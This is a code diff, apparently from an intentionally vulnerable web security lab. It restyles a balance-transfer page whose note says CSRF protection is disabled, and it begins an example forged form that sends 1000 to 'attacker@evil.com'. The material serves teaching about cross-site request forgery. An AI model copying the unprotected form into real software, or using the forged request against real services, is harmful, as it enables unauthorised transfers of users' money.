@@ -5,7 +5,7 @@
 <div class="container py-5">
     <div class="row justify-content-center">
         <div class="col-md-6">
-            <h1 style="font-size: 28px; font-weight: 700;">💸 Transfer Balance</h1>
+            <h1 style="font-size: 28px; font-weight: 700;">Transfer Balance</h1>
             <p class="text-muted mb-4">Send money to another user</p>
 
             <div class="card border-0 shadow-sm" style="border-radius: 16px;">
@@ -32,8 +32,8 @@
                 </div>
             </div>
 
-            <div class="mt-3 p-3" style="background: #fef2f2; border-radius: 8px; font-size: 13px;">
-                <strong>⚠️ CSRF Disabled:</strong> This form has no CSRF token. Create an external HTML page with:
+            <div class="lab-note">
+                <strong>CSRF Disabled:</strong> This form has no CSRF token. Create an external HTML page with:
                 <pre class="mt-2 mb-0" style="font-size: 12px;">&lt;form action="http://localhost:8000/transfer" method="POST"&gt;
   &lt;input name="to" value="attacker@evil.com"&gt;
   &lt;input name="amount" value="1000"&gt;
